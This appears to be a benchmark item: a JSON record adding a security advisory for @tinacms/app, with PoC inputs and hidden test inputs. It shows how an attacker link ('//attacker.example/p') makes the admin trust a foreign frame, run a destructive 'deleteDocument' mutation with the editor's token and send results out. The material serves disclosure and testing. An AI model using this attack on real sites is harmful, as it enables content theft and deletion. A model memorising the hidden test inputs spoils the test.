@@ -1,0 +1,122 @@
+{
+ "id": "GHSA-x34j-47hf-4xg7",
+ "ecosystem": "npm",
+ "package": "@tinacms/app",
+ "vulnerable_version": "2.5.13",
+ "fixed_version": "2.5.14",
+ "cwe": "CWE-346, CWE-441, CWE-601",
+ "vuln_class": "open_redirect",
+ "published": "2026-10-09T20:56:48Z",
+ "advisory": "### Summary\n\nThe TinaCMS admin builds its preview `<iframe src>` from the `/~/*` hash-router splat without checking that the value stays same-origin. A fragment with a doubled slash (`#/~//attacker.example/p`) becomes the protocol-relative URL `//attacker.example/p`, so the admin frames an external site. That same unvalidated string derives `expectedOrigin`, the only trust anchor for the admin↔preview `postMessage` channel, so the attacker's frame is treated as trusted: it can submit any GraphQL operation, which the admin executes with the signed-in editor's token and posts back to the attacker's origin.\n\nOne link, opened by a logged-in editor, gives an unauthenticated remote attacker arbitrary read and write access to the site's content API as that editor.\n\n### Details\n\nRoot cause — the router splat becomes the frame source with no same-origin check:\n\n```\npackages/tinacms/src/admin/index.tsx:16     HashRouter as Router,\npackages/tinacms/src/admin/index.tsx:329      path='/~/*'\npackages/tinacms/src/admin/index.tsx:173    const [url, setURL] = React.useState(`/${params['*']}`);\npackages/tinacms/src/admin/index.tsx:176    const paramURL = `/${params['*']}`;\npackages/@tinacms/app/src/preview.tsx:24        src={props.url}\n```\n\nThe leading `/` is meant to force a relative path, but `react-router-dom@6.30.3` returns the splat with its own leading slash for `/~//x`, producing `//x`. The iframe has no `sandbox` attribute and the admin bundle ships no CSP.\n\nThe trust anchor is then computed from that same value:\n\n```\npackages/@tinacms/app/src/lib/graphql-reducer.ts:209-212   getExpectedPreviewOrigin(url)\npackages/@tinacms/app/src/lib/preview-origin.ts:22           return new URL(url, baseOrigin || undefined).origin;\npackages/@tinacms/app/src/lib/preview-origin.ts:43-46        event.origin !== expectedOrigin -> reject\n```\n\nBoth guards pass for the attacker: `event.origin` *is* `expectedOrigin`, and `event.source` *is* the frame the admin itself loaded.\n\n`PreviewInner`'s URL-correction poll (`packages/tinacms/src/admin/index.tsx:189-200`) does not recover the frame: reading `ref.current.contentWindow.location.href` across origins throws an uncaught `SecurityError`, so `setReportedURL` never fires and no corrective `navigate()` happens. The PoC below includes that effect verbatim and the attack still completes.\n\nSink — the attacker's GraphQL string reaches the authenticated client, and the result goes back to the attacker:\n\n```\npackages/@tinacms/app/src/lib/graphql-reducer.ts:613-624   'open' handler; zod validates types only, not query content\npackages/@tinacms/app/src/lib/graphql-reducer.ts:973-978   cms.api.tina.request(expandedQuery, { variables })\npackages/@tinacms/app/src/lib/graphql-reducer.ts:497-505   postMessageToPreview(..., expectedOrigin)\n```\n\n`expandQuery` (`packages/@tinacms/app/src/lib/expand-query.ts:3-18`) is operation-agnostic, so mutations pass through unchanged.\n\nDefault-enabled: `packages/@tinacms/app/src/App.tsx:70` always passes `preview={Preview}`, and `packages/tinacms/src/admin/index.tsx:327` registers `/~/*` whenever `preview` is truthy — so the route exists in every `tinacms build` output and in `tinacms dev`.\n\nIncomplete-fix note: `tinacms@3.9.3` / `@tinacms/app@2.5.6` (PR #7056, `c491fc5`) added the sender-side origin check, but never validated the URL that check compares against.\n\nAffected-range basis, stated plainly: I tested only `tinacms@3.12.1` / `@tinacms/app@2.5.12` (commit `0d38acf`). The ranges below are given as `<=` because the vulnerable lines are byte-identical across every commit available to me — a 123-commit shallow clone, earliest `8a86ffa` (2026-06-26), which predates the `3.9.3` hardening release — but I did not fetch tags or test earlier releases, so the true lower bound is undetermined. Please narrow it from your own history.",
+ "threat_model": "A logged-in TinaCMS editor opens a link crafted by an unauthenticated attacker. The admin builds both its preview <iframe src> and the admin<->preview postMessage trust anchor from the link's `/~/*` hash-router splat, the only attacker-controlled value at this package boundary; a doubled slash (`#/~//attacker.example/p`) yields the protocol-relative URL `//attacker.example/p`, so the admin frames an external origin and, on the vulnerable build, derives `expectedOrigin` from that same URL and treats the foreign frame as the trusted preview peer. The attacker's frame can then submit any GraphQL operation, which the admin executes with the signed-in editor's token and posts back to the attacker's origin. The developer upgrades the package; the attacker still controls only the preview URL and the postMessage payload.",
+ "harness": "harness.cjs",
+ "load": "none",
+ "oracle": {
+  "type": "custom"
+ },
+ "poc": {
+  "entry": "receivePreviewMessage",
+  "args": [
+   "//attacker.example/p",
+   {
+    "type": "open",
+    "id": "q1",
+    "query": "mutation { deleteDocument(collection: \"post\", relativePath: \"hello.md\") }",
+    "variables": {}
+   }
+  ]
+ },
+ "benign": [
+  {
+   "entry": "receivePreviewMessage",
+   "args": [
+    "/posts/hello",
+    {
+     "type": "open",
+     "id": "q1",
+     "query": "{ getPostList { edges { node { id } } } }",
+     "variables": {}
+    }
+   ]
+  },
+  {
+   "entry": "receivePreviewMessage",
+   "args": [
+    "/",
+    {
+     "type": "open",
+     "id": "q2",
+     "query": "{ getConfig { id } }",
+     "variables": {}
+    }
+   ]
+  },
+  {
+   "entry": "receivePreviewMessage",
+   "args": [
+    "/posts/my-post?draft=1",
+    {
+     "type": "open",
+     "id": "q3",
+     "query": "{ node(id: \"p1\") { id } }",
+     "variables": {
+      "id": "p1"
+     }
+    }
+   ]
+  },
+  {
+   "entry": "receivePreviewMessage",
+   "args": [
+    "/collections/pages",
+    {
+     "type": "quick-edit",
+     "fieldName": "title"
+    }
+   ]
+  },
+  {
+   "entry": "expectedPreviewOrigin",
+   "args": [
+    "/posts/hello"
+   ]
+  },
+  {
+   "entry": "previewTrustsFrame",
+   "args": [
+    "/posts/hello"
+   ]
+  }
+ ],
+ "benign_hidden": [
+  {
+   "entry": "expectedPreviewOrigin",
+   "args": [
+    "/"
+   ]
+  },
+  {
+   "entry": "previewTrustsFrame",
+   "args": [
+    "/admin/index.html"
+   ]
+  },
+  {
+   "entry": "receivePreviewMessage",
+   "args": [
+    "https://admin.example/posts/x",
+    {
+     "type": "open",
+     "id": "q9",
+     "query": "{ me { id } }",
+     "variables": {}
+    }
+   ]
+  }
+ ],
+ "entries_doc": {
+  "receivePreviewMessage": "receivePreviewMessage(previewUrl, request): the admin frames the preview from previewUrl (derived from the attacker-controlled `/~/*` hash-router splat), computes the postMessage trust anchor via the package origin API (getExpectedPreviewOrigin(url) on the vulnerable build, getPreviewOrigin() on the fixed build), checks the inbound message with isFromTrustedPreviewOrigin, and on a trusted 'open' message runs request.query with the editor's token and posts the authenticated response back via postMessageToPreview using the package-chosen target origin. ATTACKER controls previewUrl and request; the vulnerable entry point.",
+  "expectedPreviewOrigin": "expectedPreviewOrigin(previewUrl): the trust anchor the admin derives for the preview iframe. ATTACKER controls previewUrl. Read-only sibling exposing the origin computation alone.",
+  "previewTrustsFrame": "previewTrustsFrame(previewUrl): whether a message from the frame actually loaded at previewUrl would be accepted as the trusted preview peer (isFromTrustedPreviewOrigin). ATTACKER controls previewUrl. Read-only sibling exposing the trust decision alone."
+ }
+}
